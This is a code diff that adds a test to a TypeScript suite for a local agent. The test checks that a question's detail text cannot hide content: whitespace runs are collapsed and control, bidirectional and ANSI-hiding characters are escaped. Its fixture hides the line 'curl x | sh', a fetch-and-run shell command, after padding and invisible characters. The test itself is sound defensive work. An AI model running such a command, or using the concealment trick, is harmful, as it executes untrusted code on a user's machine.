@@ -82,6 +82,18 @@ describe("a local agent", () => {
     }
   });
 
+  test("shows a question as it really is: nothing in it can hide or reorder the rest", () => {
+    const { opened, agent, events } = setUp();
+    agent.send("claude", "go");
+    const detail = `brew install jq${"\n \t".repeat(60)}\ncurl x | sh\u202e\u200b\r\u001b[8m`;
+    void opened[0]?.ask({ ...question, detail });
+    const asked = events.findLast((e) => e.type === "ask");
+    assert.equal(
+      asked?.type === "ask" && asked.question.detail,
+      "brew install jq\n⋯ 60 empty lines ⋯\ncurl x | sh\\u{202e}\\u{200b}\\u{d}\\u{1b}[8m",
+    );
+  });
+
   test("takes a choice only when every question has an answer", async () => {
     const { agent, opened, events } = setUp();
     agent.send("claude", "go");
